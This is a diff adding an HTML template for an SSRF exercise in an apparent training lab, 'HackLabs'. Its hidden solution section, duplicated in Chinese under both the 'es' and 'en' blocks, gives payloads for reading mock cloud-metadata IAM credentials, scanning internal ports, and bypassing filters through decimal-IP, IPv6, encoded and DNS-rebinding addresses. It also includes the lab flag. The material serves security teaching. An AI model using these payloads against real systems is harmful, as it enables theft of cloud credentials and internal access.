@@ -1,0 +1,102 @@
+{% extends "base.html" %}
+{% block title %}SSRF – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <form method="GET" action="/ssrf" class="space-y-3">
+      <div>
+        <label class="block text-xs text-gray-500 dark:text-gray-400 mb-1 font-medium" data-i18n="ssrf_label">目标 URL</label>
+        <input type="text" name="url" value="{{ url | e }}" placeholder="http://..."
+               class="hl-input font-mono" />
+      </div>
+      <button type="submit" class="btn-primary" data-i18n="btn_fetch">获取</button>
+    </form>
+  </div>
+
+  {% if error %}
+  <div class="alert-error mb-4 text-xs font-mono">{{ error }}</div>
+  {% endif %}
+  {% if content %}
+  <div class="hl-card mb-4">
+    <div class="text-xs font-mono mb-2" style="color:var(--hl-primary)"><span data-i18n="ssrf_response">来自的响应:</span> {{ url }}</div>
+    {% set first_char = content.lstrip()[0] if content.lstrip() else '' %}
+    {% if first_char in ['{', '['] %}
+    <pre class="text-green-400 text-xs whitespace-pre-wrap max-h-80 overflow-y-auto font-mono">{{ content }}</pre>
+    {% else %}
+    <pre class="text-gray-700 dark:text-gray-300 text-xs whitespace-pre-wrap max-h-80 overflow-y-auto">{{ content | truncate(2000, True, '...') }}</pre>
+    {% endif %}
+  </div>
+  {% endif %}
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>简单模式 — 直接访问内部服务</h3>
+    <ol>
+      <li>访问模拟的云元数据端点:
+        <pre>http://localhost:5000/internal/cloud-metadata</pre></li>
+      <li>枚举模拟的 AWS IAM 凭证:
+        <pre>http://localhost:5000/internal/cloud-metadata/iam/security-credentials/hacklabs-ec2-role</pre></li>
+      <li>获取模拟的 AWS 凭证（JSON 中包含 flag）:
+        <pre>curl "http://localhost:5000/ssrf?url=http://localhost:5000/internal/cloud-metadata/iam/security-credentials/hacklabs-ec2-role"</pre></li>
+      <li>Flag: <code>HL{55rf_cl0ud_m3t4d4t4}</code> (位于 JSON 响应中)</li>
+      <li>扫描内部端口以探测运行中的服务:
+        <pre>http://localhost:22    # 检测到 SSH
+http://localhost:3306  # 检测到 MySQL</pre></li>
+    </ol>
+    <h3>中等模式 — 绕过黑名单 (localhost/127.0.0.1 被阻止)</h3>
+    <ol>
+      <li>使用 127.0.0.1 的十进制等价形式 (2130706433):
+        <pre>http://2130706433:5000/internal/cloud-metadata</pre></li>
+      <li>使用该替代 IP 访问元数据，方法与简单模式相同。</li>
+    </ol>
+    <h3>困难模式 — 绕过严格白名单</h3>
+    <ol>
+      <li>IPv6 环回地址（如果未被阻止）:
+        <pre>http://[::1]:5000/internal/cloud-metadata</pre></li>
+      <li>双重 URL 编码以绕过基于字符串的验证:
+        <pre>http://127%2e0%2e0%2e1:5000/internal/cloud-metadata</pre></li>
+      <li>结合开放重定向实验：使用一个服务器端点，该端点会重定向到内部目标。</li>
+      <li>DNS 重绑定：使用一个解析到 127.0.0.1 的外部服务（例如 <code>7f000001.nip.io</code>）:
+        <pre>http://7f000001.nip.io:5000/internal/cloud-metadata</pre></li>
+    </ol>
+    <h3>工具</h3>
+    <div><span class="tools-badge">curl</span> <span class="tools-badge">Burp Suite</span> <span class="tools-badge">ffuf</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>简单模式 — 直接访问内部服务</h3>
+    <ol>
+      <li>访问模拟的云元数据端点:
+        <pre>http://localhost:5000/internal/cloud-metadata</pre></li>
+      <li>枚举模拟的 AWS IAM 凭证:
+        <pre>http://localhost:5000/internal/cloud-metadata/iam/security-credentials/hacklabs-ec2-role</pre></li>
+      <li>获取模拟的 AWS 凭证（JSON 中包含 flag）:
+        <pre>curl "http://localhost:5000/ssrf?url=http://localhost:5000/internal/cloud-metadata/iam/security-credentials/hacklabs-ec2-role"</pre></li>
+      <li>Flag: <code>HL{55rf_cl0ud_m3t4d4t4}</code> (位于 JSON 响应中)</li>
+      <li>扫描内部端口以探测运行中的服务:
+        <pre>http://localhost:22    # 检测到 SSH
+http://localhost:3306  # 检测到 MySQL</pre></li>
+    </ol>
+    <h3>中等模式 — 绕过黑名单 (localhost/127.0.0.1 被阻止)</h3>
+    <ol>
+      <li>使用 127.0.0.1 的十进制等价形式 (2130706433):
+        <pre>http://2130706433:5000/internal/cloud-metadata</pre></li>
+      <li>使用该替代 IP 访问元数据，方法与简单模式相同。</li>
+    </ol>
+    <h3>困难模式 — 绕过严格白名单</h3>
+    <ol>
+      <li>IPv6 环回地址（如果未被阻止）:
+        <pre>http://[::1]:5000/internal/cloud-metadata</pre></li>
+      <li>双重 URL 编码以绕过基于字符串的验证:
+        <pre>http://127%2e0%2e0%2e1:5000/internal/cloud-metadata</pre></li>
+      <li>结合开放重定向实验：使用一个服务器端点，该端点会重定向到内部目标。</li>
+      <li>DNS 重绑定：使用一个解析到 127.0.0.1 的外部服务（例如 <code>7f000001.nip.io</code>）:
+        <pre>http://7f000001.nip.io:5000/internal/cloud-metadata</pre></li>
+    </ol>
+    <h3>工具</h3>
+    <div><span class="tools-badge">curl</span> <span class="tools-badge">Burp Suite</span> <span class="tools-badge">ffuf</span></div>
+  </div>
+</div>
+{% endblock %}
